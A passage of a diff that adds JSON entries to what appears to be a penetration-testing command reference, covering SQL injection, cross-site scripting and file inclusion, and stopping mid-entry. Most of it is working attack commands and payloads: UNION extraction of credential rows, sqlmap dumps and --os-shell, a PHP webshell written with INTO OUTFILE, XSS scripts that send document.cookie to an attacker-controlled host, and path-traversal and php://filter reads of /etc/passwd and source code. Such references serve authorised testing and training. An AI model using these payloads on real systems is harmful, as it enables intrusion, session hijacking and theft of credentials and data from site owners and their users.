@@ -14294,6 +14294,1600 @@
    "commandCount": 13
   },
   {
+   "slug": "sql-injection",
+   "title": "SQL Injection — Complete Command Reference",
+   "navTitle": "",
+   "icon": "💉",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 20,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "sqli"
+   ],
+   "description": "SQL injection is the web bug with the highest ceiling: one quote in a parameter can become database read, file read, file write, or authentication bypass. Work in one direction — confirm the injection, learn the query shape, extract data in-band, and only fall back to blind techniques when the page stops showing output. Automate last, not first, so you can explain every result.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "sql-injection-detect-sql-injection",
+     "title": "Detect SQL injection",
+     "rawTitle": "Detect SQL injection",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "sql-injection-01",
+       "n": "01",
+       "title": "Probe the parameter",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?id=1'\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1%27\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1 AND 1=1\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1 AND 1=2\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND '1'='1\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND '1'='2\""
+        },
+        {
+         "lang": "text",
+         "code": "'\n'\n1 AND 1=1\n1 AND 1=2\n1' AND '1'='1\n1' AND '1'='2"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a database error on the bare quote, or a page that renders normally for `1=1` and breaks for `1=2`.",
+        "decision": "a pair of true/false responses differs → the parameter is injectable; go to Step 02. Only a generic error → keep the error text, it often names the DBMS. Nothing changes → test headers, cookies, and JSON bodies before giving up.",
+        "next": "Step 02.",
+        "mistake": "stopping after one quote. Numeric, string, and parenthesis contexts all behave differently; try `1)`, `1'`, `1\"`, and `1')`.",
+        "evidence": "the exact request, the true response, and the false response."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "sqli",
+       "tags": [
+        "sqli"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "sql-injection-02",
+       "n": "02",
+       "title": "Find the column count",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?id=1' ORDER BY 1-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' ORDER BY 5-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' UNION SELECT NULL-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' UNION SELECT NULL,NULL,NULL,NULL-- -\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`ORDER BY` succeeds up to N and errors at N+1, or `UNION SELECT` only succeeds when the column count matches.",
+        "decision": "column count known → Step 03. `ORDER BY` is filtered → use `UNION SELECT NULL` counting; it works even when errors are hidden.",
+        "next": "Step 03.",
+        "mistake": "using `--` without a trailing space or `+` in a URL. MySQL needs `-- -`, `#`, or `/* */`; MSSQL needs `--`.",
+        "evidence": "the successful column count and the comment syntax that worked."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "sqli",
+       "tags": [
+        "sqli"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "sql-injection-enumerate",
+     "title": "Enumerate",
+     "rawTitle": "Enumerate",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "sql-injection-03",
+       "n": "03",
+       "title": "Extract data in-band",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,2,3,4-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,@@version,user(),database()-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,table_name,3,4 FROM information_schema.tables-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,column_name,3,4 FROM information_schema.columns WHERE table_name='users'-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,username,password,4 FROM users-- -\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "numbers or strings reflected in the page, then the database version, the current user, and rows from `information_schema`.",
+        "decision": "reflected columns return data → keep extracting and go to Step 07 if you need files. No reflection but the query runs → Step 04 or Step 05.",
+        "next": "Step 04, Step 05, or Step 07.",
+        "mistake": "putting the payload in a column that is not rendered. Map which of `1,2,3,4` appears before adding real queries.",
+        "evidence": "the version string, the table list, and the credential rows (redacted)."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "sqli",
+       "tags": [
+        "sqli"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "sql-injection-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "sql-injection-04",
+       "n": "04",
+       "title": "Boolean-based blind",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND SUBSTRING(database(),1,1)='a'-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND ASCII(SUBSTRING(database(),1,1))>77-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND (SELECT COUNT(*) FROM users)>0-- -\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "two stable page states — one for true, one for false — that you can tell apart by length, text, or status.",
+        "decision": "the two states are reliable → automate the comparison in Step 06. The page always looks the same → Step 05.",
+        "next": "Step 05 or Step 06.",
+        "mistake": "comparing the whole page when only one element changes. Baseline the response size and diff it (`wc -c`), or grep for a marker string.",
+        "evidence": "the true/false pair and the recovered characters with the request that produced each."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "sqli",
+       "tags": [
+        "sqli"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "sql-injection-05",
+       "n": "05",
+       "title": "Time-based blind",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -w '%{time_total}\\n' -o /dev/null \"http://<TARGET_IP>/<PATH>?id=1' AND SLEEP(5)-- -\"\ncurl -sS -w '%{time_total}\\n' -o /dev/null \"http://<TARGET_IP>/<PATH>?id=1'; WAITFOR DELAY '0:0:5'-- -\"\ncurl -sS -w '%{time_total}\\n' -o /dev/null \"http://<TARGET_IP>/<PATH>?id=1' AND pg_sleep(5)-- -\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "roughly five seconds of extra latency for the injected request and no delay for the control.",
+        "decision": "the delay is repeatable → use `sqlmap` in Step 06 with `--technique=T`. Delay appears on every request → the network or a WAF is the cause, not the query.",
+        "next": "Step 06.",
+        "mistake": "trusting a single slow response. Run the control and the payload three times each; time-based results are noisy.",
+        "evidence": "the timings for payload and control, with the DBMS-specific delay function."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "sqli",
+       "tags": [
+        "sqli"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "sql-injection-06",
+       "n": "06",
+       "title": "Automate with sqlmap",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch --dbs\nsqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch -D <DATABASE> --tables\nsqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch -D <DATABASE> -T users --dump\nsqlmap -r request.txt --batch --level 3 --risk 2 --technique=BEUST\nsqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch --os-shell"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the injection type, the back-end DBMS, and the dumped rows.",
+        "decision": "sqlmap confirms a technique you already proved → good. sqlmap finds something you did not → go back to Step 01 and understand it manually before reporting it.",
+        "next": "Step 07 or credential reuse.",
+        "mistake": "letting `--os-shell` write to the target as a first test. It is state-changing; get authorisation and prefer `--file-read`.",
+        "evidence": "the sqlmap log, the DBMS, and the dumped table."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "sqli",
+       "tags": [
+        "sqli"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "sql-injection-07",
+       "n": "07",
+       "title": "Read and write files",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch --file-read=\"/etc/passwd\"\nsqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch --file-write=./shell.php --file-dest=\"/var/www/html/shell.php\"\ncurl -sS \"http://<TARGET_IP>/shell.php?cmd=id\""
+        },
+        {
+         "lang": "text",
+         "code": "' UNION SELECT LOAD_FILE('/etc/passwd'),2,3,4-- -\n' UNION SELECT '<?php system($_GET[\"cmd\"]); ?>',2,3,4 INTO OUTFILE '/var/www/html/shell.php'-- -"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the database user has `FILE` (MySQL) or the equivalent bulk/file privilege, and you know the target OS. Writing files changes the target; confirm scope first.",
+        "lookFor": "file contents in the response, or a written file that the web server executes.",
+        "decision": "read works → harvest configs and keys. Write works → upload a harmless canary, then a webshell only on an authorised target, and remove it afterwards.",
+        "next": "local enumeration from the webshell.",
+        "mistake": "guessing the webroot. Read the web server config or an error page first; `INTO OUTFILE` fails silently on a wrong path.",
+        "evidence": "the file path, the read-back, and the webshell command output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "sqli",
+       "tags": [
+        "sqli"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "sql-injection-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Quote causes an error",
+         "Map the context (Step 01)",
+         "Assume MySQL"
+        ],
+        [
+         "True/false responses differ",
+         "UNION or boolean (Steps 02–04)",
+         "Jump straight to sqlmap"
+        ],
+        [
+         "Page shows no output",
+         "Time-based (Step 05)",
+         "Declare it unexploitable"
+        ],
+        [
+         "Column count known",
+         "UNION extract (Step 03)",
+         "Guess column names"
+        ],
+        [
+         "`FILE` privilege",
+         "Read files (Step 07)",
+         "Write to a live site unapproved"
+        ],
+        [
+         "Credentials dumped",
+         "Reuse them (Passwords page)",
+         "Stop at the dump"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "sql-injection-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`You have an error in your SQL syntax`",
+         "Quote broke the query",
+         "Good sign; adjust the comment syntax"
+        ],
+        [
+         "Every request returns the same page",
+         "Errors hidden, output not reflected",
+         "Try boolean then time-based"
+        ],
+        [
+         "`UNION` column mismatch",
+         "Wrong column count",
+         "Recount with `ORDER BY`"
+        ],
+        [
+         "`--` ignored",
+         "Missing space after the comment",
+         "Use `-- -`, `#`, or `/* */`"
+        ],
+        [
+         "sqlmap says \"not injectable\"",
+         "WAF, CSRF token, or wrong parameter",
+         "Save the request (`-r`), add cookies and headers"
+        ],
+        [
+         "Delay in every response",
+         "Network jitter or WAF throttling",
+         "Re-baseline and repeat the control"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "sql-injection-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The vulnerable URL, parameter, and the exact payload.",
+        "The injection type and back-end DBMS.",
+        "The true/false or timing proof that confirmed it.",
+        "Every table and row you extracted (redact secrets in the report).",
+        "For file access: the path, the contents, and the cleanup."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "sql-injection-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`sqlmap -hh`, `man curl`.",
+        "PortSwigger SQL injection:",
+        "OWASP WSTG, injection testing:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "sql-injection-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `sqlmap` and `curl`. No target was contacted, so every step is **Documented**. Injection syntax is DBMS dependent; Step 07 is **Advanced**, can change the target, and needs authorisation."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 9
+  },
+  {
+   "slug": "xss",
+   "title": "Cross-Site Scripting — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🧪",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 30,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "xss"
+   ],
+   "description": "cross-site scripting turns your input into someone else's browser executing your JavaScript. The bug is easy to find and easy to report badly, so the job is to prove execution in a specific context and then show impact — a stolen session, a changed page, or an action taken as the victim. Reflected, stored, and DOM XSS fail in different places; test all three.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "xss-detect-xss",
+     "title": "Detect XSS",
+     "rawTitle": "Detect XSS",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "xss-01",
+       "n": "01",
+       "title": "Find the reflection",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?q=canary1337\" | grep -n \"canary1337\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?q=%3Cb%3Ecanary1337%3C%2Fb%3E\" | grep -n \"canary1337\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"name=canary1337&comment=test\" | grep -n \"canary1337\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the canary echoed into the HTML, an attribute, a JavaScript block, or a JSON response.",
+        "decision": "the canary appears unencoded → Step 02. It appears HTML-encoded → try an attribute or JavaScript context anyway; entity encoding is not enough inside a script. It never appears → the value may be stored and shown elsewhere.",
+        "next": "Step 02.",
+        "mistake": "testing only the visible query string. Check headers (`User-Agent`, `Referer`), cookies, hidden form fields, and JSON bodies too.",
+        "evidence": "the request, the response line containing the canary, and the surrounding markup."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xss",
+       "tags": [
+        "xss"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "xss-02",
+       "n": "02",
+       "title": "Test the execution context",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "canary1337<script>alert(1)</script>\n\"><script>alert(1)</script>\n'><script>alert(1)</script>\n</title><script>alert(1)</script>\njavascript:alert(1)"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?q=%22%3E%3Cscript%3Ealert(1)%3C%2Fscript%3E\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?q=%27%3E%3Cscript%3Ealert(1)%3C%2Fscript%3E\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a dialog in a real browser, or a payload that closes the existing tag and opens a script tag in the response.",
+        "decision": "execution confirmed → Step 03 (stored) or Step 04 (DOM). Only markup injected but no execution → the context is wrong; inspect whether you are inside an attribute, a string, or a comment.",
+        "next": "Step 03 or Step 04.",
+        "mistake": "trusting `curl` output as proof of execution. Only a browser dialog, a callback, or a DOM change proves JavaScript ran.",
+        "evidence": "a screenshot of the dialog with the URL bar visible, or the callback hit."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xss",
+       "tags": [
+        "xss"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "xss-03",
+       "n": "03",
+       "title": "Confirm stored XSS",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"name=<script>alert(1)</script>&comment=stored-test\"\ncurl -sS \"http://<TARGET_IP>/<PATH>\" | grep -n \"alert(1)\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the payload stored and served back on a later request, especially on a page an administrator will open.",
+        "decision": "it persists and executes on reload → Step 05 for impact. It only reflects once → that is reflected XSS; keep it but do not call it stored.",
+        "next": "Step 05.",
+        "mistake": "leaving a stored payload on a shared target. Record it, then remove or ask the owner to remove it.",
+        "evidence": "the create request, the page that serves it, and the browser execution."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xss",
+       "tags": [
+        "xss"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "xss-04",
+       "n": "04",
+       "title": "Confirm DOM XSS",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>\" | grep -nE \"innerHTML|document\\.write|eval\\(|location\\.hash|location\\.search\"\ncurl -sS \"http://<TARGET_IP>/<PATH>#<img src=x onerror=alert(1)>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a sink (`innerHTML`, `document.write`, `eval`, `srcdoc`) fed by `location.hash`, `location.search`, or `postMessage`.",
+        "decision": "the payload fires without a server round trip → DOM XSS; the server never sees it, so a WAF will not help. Nothing fires → the sink is safe or sanitising.",
+        "next": "Step 05.",
+        "mistake": "sending the DOM payload as a query parameter. If the sink reads `location.hash`, the payload must be after `#`.",
+        "evidence": "the source line, the sink, and the browser execution with the URL."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xss",
+       "tags": [
+        "xss"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xss-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "xss-05",
+       "n": "05",
+       "title": "Steal the session cookie",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "mkdir -p /tmp/xss && cd /tmp/xss\npython3 -m http.server 80"
+        },
+        {
+         "lang": "text",
+         "code": "<script>new Image().src=\"http://<ATTACKER_IP>/c=\"+document.cookie;</script>\n<script>fetch(\"http://<ATTACKER_IP>/c=\"+encodeURIComponent(document.cookie))</script>"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS -b \"PHPSESSID=<COOKIE_VALUE>\" \"http://<TARGET_IP>/<PATH>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the cookie is not `HttpOnly`, and you can reach the target from your listener. This is an attack on a real user session; only run it on an authorised lab.",
+        "lookFor": "a GET request in the listener log containing the victim's cookie, then an authenticated page when you replay it.",
+        "decision": "the cookie replays as the victim → Step 06 for impact. The cookie is `HttpOnly` → it will not be readable; use a different impact (CSRF-style action, credential phishing).",
+        "next": "Step 06.",
+        "mistake": "using a payload that breaks on a quote or a slash. Test the exact payload in the target context before sending it to a victim.",
+        "evidence": "the listener log, the cookie value (redacted), and the authenticated response."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xss",
+       "tags": [
+        "xss"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "xss-06",
+       "n": "06",
+       "title": "Prove impact without a session",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "<script>fetch(\"/profile\",{method:\"POST\",headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"},body:\"email=attacker@example.com\"})</script>\n<script>document.body.innerHTML=\"<h1>Session expired — log in again</h1>\"</script>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the victim's account changed, a form submitted, or a visible defacement on the page.",
+        "decision": "a state change is confirmed → that is your impact. No state change → report the execution with the context and note the `HttpOnly`/CSRF-token limits.",
+        "next": "evidence capture and cleanup.",
+        "mistake": "claiming account takeover from an alert box. Execution alone is low impact; show what the script could do as the victim.",
+        "evidence": "the before/after state, the request the victim's browser made, and the screenshot."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xss",
+       "tags": [
+        "xss"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xss-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Canary reflected unencoded",
+         "Test the context (Step 02)",
+         "Assume it executes"
+        ],
+        [
+         "Payload persists",
+         "Stored XSS (Step 03)",
+         "Leave it on a shared host"
+        ],
+        [
+         "No server echo, sink in JS",
+         "DOM XSS (Step 04)",
+         "Send the payload as a query string"
+        ],
+        [
+         "`HttpOnly` cookie",
+         "Prove a state change (Step 06)",
+         "Claim cookie theft"
+        ],
+        [
+         "Admin views the page",
+         "Session theft (Step 05)",
+         "Skip the victim-context proof"
+        ],
+        [
+         "Encoding blocks tags",
+         "Try an attribute/JS context",
+         "Give up after one payload"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xss-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Payload shows as text",
+         "HTML-encoded output",
+         "Try an attribute or script context"
+        ],
+        [
+         "Dialog never appears",
+         "Wrong context or CSP",
+         "Check the console and the CSP header"
+        ],
+        [
+         "Cookie empty in listener",
+         "`HttpOnly` set",
+         "Use a different impact"
+        ],
+        [
+         "Works in curl, not browser",
+         "Browser sanitises or blocks",
+         "Test in a real browser"
+        ],
+        [
+         "Payload stripped",
+         "WAF or input filter",
+         "Try event handlers, encoding, or a different sink"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xss-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The vulnerable parameter and the request that carries the payload.",
+        "The exact context (HTML, attribute, JS string, DOM sink).",
+        "A browser screenshot showing execution and the URL.",
+        "For impact: the stolen cookie (redacted), the state change, or the defacement.",
+        "Cleanup of any stored payload."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xss-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man curl`.",
+        "OWASP XSS prevention:",
+        "PortSwigger XSS:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xss-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands and payloads were adapted from the private lotus-vault field notes and checked against the locally installed `curl` and `python3`. No browser or target was used, so every step is **Documented**. `HttpOnly`, CSP, and WAF behaviour are environment dependent; Steps 05–06 are **Conditional** and must only run against an authorised lab."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 9
+  },
+  {
+   "slug": "file-inclusion",
+   "title": "File Inclusion — LFI, RFI & Wrappers",
+   "navTitle": "",
+   "icon": "📂",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 40,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "lfi"
+   ],
+   "description": "file inclusion is a parameter that takes a filename and loads it. The first win is arbitrary file read; the second is code execution through a wrapper, a log, or an uploaded file. LFI is common in PHP applications, and the escalation path is usually `php://filter` to read source, then `php://input`, `data://`, or log poisoning to run code. Treat every read as a lead: configs hold credentials and source code holds the next bug.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "file-inclusion-detect-lfi",
+     "title": "Detect LFI",
+     "rawTitle": "Detect LFI",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-inclusion-01",
+       "n": "01",
+       "title": "Confirm the parameter loads a file",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=/etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=....//....//....//....//etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=php://filter/convert.base64-encode/resource=index.php\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`root:x:0:0` in the response, or a base64 blob that decodes to source code.",
+        "decision": "`/etc/passwd` reads → Step 02. Traversal is stripped but the parameter still changes the page → Step 03. The parameter is a fixed template name → the page is not LFI.",
+        "next": "Step 02.",
+        "mistake": "adding `.php` when the code appends its own extension. Test the value that makes the server read a file, not the value you wish it read.",
+        "evidence": "the request, the path that worked, and the first lines of the file."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "lfi",
+       "tags": [
+        "lfi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-inclusion-02",
+       "n": "02",
+       "title": "Map the traversal depth",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../../etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=/etc/passwd%00\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=....//....//....//etc/passwd\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the shallowest path that still reads the file, and whether a null byte or double-dot trick is accepted.",
+        "decision": "absolute path works → simplest form; keep it. Only relative works → note the depth for later payloads.",
+        "next": "Step 03.",
+        "mistake": "assuming the working directory. Test absolute and several depths; the number of `../` depends on the include path, not on the URL.",
+        "evidence": "the working traversal string and the file it returned."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "lfi",
+       "tags": [
+        "lfi"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-inclusion-enumerate",
+     "title": "Enumerate",
+     "rawTitle": "Enumerate",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-inclusion-03",
+       "n": "03",
+       "title": "Read source with php://filter",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=php://filter/convert.base64-encode/resource=<FILE>\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=php://filter/read=convert.base64-encode/resource=../../../../var/www/html/index.php\" | base64 -d\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=php://filter/convert.base64-encode/resource=../../../../etc/php/8.1/apache2/php.ini\" | base64 -d | grep -iE \"allow_url_include|allow_url_fopen|disable_functions\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "readable PHP source with credentials, include paths, and database names; `allow_url_include=On` enables wrappers in Step 04.",
+        "decision": "source reads → search it for credentials and sinks. `allow_url_include` is `Off` → skip `data://` and `php://input`; use log poisoning in Step 05.",
+        "next": "Step 04 or Step 05.",
+        "mistake": "forgetting to decode the base64. The raw response is not source; pipe it through `base64 -d`.",
+        "evidence": "the source file, its path, and the configuration values found."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "lfi",
+       "tags": [
+        "lfi"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-inclusion-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-inclusion-04",
+       "n": "04",
+       "title": "Execute code through a wrapper",
